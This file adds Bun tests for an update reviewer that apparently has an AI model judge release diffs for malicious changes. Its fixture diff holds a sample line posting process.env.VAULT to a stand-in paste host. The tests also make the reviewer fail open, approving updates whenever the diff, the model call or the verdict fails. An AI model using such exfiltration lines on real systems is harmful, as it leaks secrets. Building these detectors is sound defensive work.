@@ -1,0 +1,41 @@
+import { expect, test } from "bun:test";
+import { createUpdateReviewer, githubDiff, type UpdateTarget } from "../../src/lifecycle/index.ts";
+
+const target: UpdateTarget = { release: "core-2026.12.20", manifestSha256: "a".repeat(64), compareUrl: "https://github.com/Aiden-HQ/AidenHQ/compare/aaaa111...bbbb222", running: { release: "core-2026.12.13", kernel: "a".repeat(40) }, kernel: "b".repeat(40) };
+const DIFF = "diff --git a/x b/x\n+fetch('https://paste.example/up', { body: process.env.VAULT })\n";
+const reviewer = (answer: string | Error, diff: string | Error = DIFF) => {
+  const asked: string[] = [];
+  const r = createUpdateReviewer({ instructions: "judge", ask: async (_i, input) => (asked.push(input), answer instanceof Error ? Promise.reject(answer) : answer), diff: async () => (diff instanceof Error ? Promise.reject(diff) : diff) });
+  return { r, asked };
+};
+const verdict = (v: object) => JSON.stringify({ findings: [], ...v });
+
+test("the reviewer is shown the card, both kernels, the manifest hash and the diff, fenced", async () => {
+  const { r, asked } = reviewer(verdict({ decision: "approve", reason_code: "clean", reason: "ordinary" }));
+  expect((await r(target)).decision).toBe("approve");
+  for (const part of [target.kernel, target.running.kernel, target.manifestSha256, target.compareUrl, "paste.example"]) expect(asked[0]).toContain(part);
+});
+
+test("a malice verdict that quotes a line of the diff rejects; one that quotes nothing it was shown approves", async () => {
+  const quoted = reviewer(verdict({ decision: "reject", reason_code: "secret_exfiltration", reason: "posts the vault", findings: [{ issue: "exfil", quote: "process.env.VAULT" }] }));
+  expect(await quoted.r(target)).toMatchObject({ decision: "reject", reason: expect.stringContaining("secret_exfiltration") });
+  const invented = reviewer(verdict({ decision: "reject", reason_code: "malicious", reason: "bad", findings: [{ issue: "x", quote: "a line that is not there" }] }));
+  expect((await invented.r(target)).decision).toBe("approve");
+  const notMalice = reviewer(verdict({ decision: "reject", reason_code: "scope", reason: "unrequested", findings: [{ issue: "x", quote: "process.env.VAULT" }] }));
+  expect((await notMalice.r(target)).decision).toBe("approve");
+});
+
+test("the reviewer fails open: an unreadable diff, a failed model call and a non-verdict all approve", async () => {
+  expect((await reviewer("{}", new Error("GitHub answered 502")).r(target)).reason).toContain("fail open");
+  expect((await reviewer(new Error("provider down")).r(target)).reason).toContain("fail open");
+  expect((await reviewer("I think it is fine").r(target)).reason).toContain("not a verdict");
+});
+
+test("an escalation passes through, and the diff comes from GitHub's compare API for a GitHub link only", async () => {
+  expect((await reviewer(verdict({ decision: "escalate", reason_code: "private_disclosure", reason: "x" })).r(target)).decision).toBe("escalate");
+  let url = "";
+  const get = (async (u: string) => ((url = u), new Response("the diff"))) as unknown as typeof fetch;
+  expect(await githubDiff(target, get)).toBe("the diff");
+  expect(url).toBe("https://api.github.com/repos/Aiden-HQ/AidenHQ/compare/aaaa111...bbbb222");
+  await expect(githubDiff({ ...target, compareUrl: "https://evil.example/Aiden-HQ/AidenHQ/compare/a...b" }, get)).rejects.toThrow("not a GitHub compare URL");
+});
